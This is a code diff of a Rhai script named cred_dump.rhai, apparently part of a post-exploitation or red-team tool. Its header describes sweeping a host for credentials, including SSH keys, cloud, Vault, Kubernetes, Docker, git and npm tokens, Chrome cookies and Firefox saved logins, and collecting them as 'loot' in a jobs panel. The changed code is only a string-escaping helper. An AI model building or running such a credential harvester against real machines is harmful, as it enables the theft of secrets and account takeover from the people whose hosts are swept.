@@ -1,20 +1,24 @@
 // cred_dump.rhai - full credential sweep.
 //
 // One pass over every credential source the scripting API exposes:
-//   files   : ssh private keys, ~/.aws, ~/.vault-token, ~/.kube/config,
-//             ~/.docker/config.json, ~/.git-credentials, ~/.npmrc
-//   browser : Chrome cookies (DPAPI on Windows, keyring AES on Linux),
-//             Firefox logins.json (NSS ciphertext, offline decrypt)
+// files: ssh private keys, ~/.aws, ~/.vault-token, ~/.kube/config,
+// ~/.docker/config.json, ~/.git-credentials, ~/.npmrc
+// browser: Chrome cookies (DPAPI on Windows, keyring AES on Linux),
+// Firefox logins.json (NSS ciphertext, offline decrypt)
 //
 // Windows-only decryptions are OS-gated and say so in the output; missing
 // files are reported as absent, never as empty secrets. Output is a single
 // JSON document on stdout (lands in the Jobs panel / history for loot).
 
 fn esc(s) {
-    let r  = s.replace("\\", "\\\\");
-    let r2 = r.replace("\"", "\\\"");
-    let r3 = r2.replace("\n", "\\n");
-    return r3.replace("\r", "\\r");
+    // rhai 1.24: String::replace mutates in place and returns () -
+    // statement form on a local copy, then return the mutated value.
+    let r = s;
+    r.replace("\\", "\\\\");
+    r.replace("\"", "\\\"");
+    r.replace("\n", "\\n");
+    r.replace("\r", "\\r");
+    return r;
 }
 
 // Present-or-empty: readers return "Error: ..." when the file is absent.
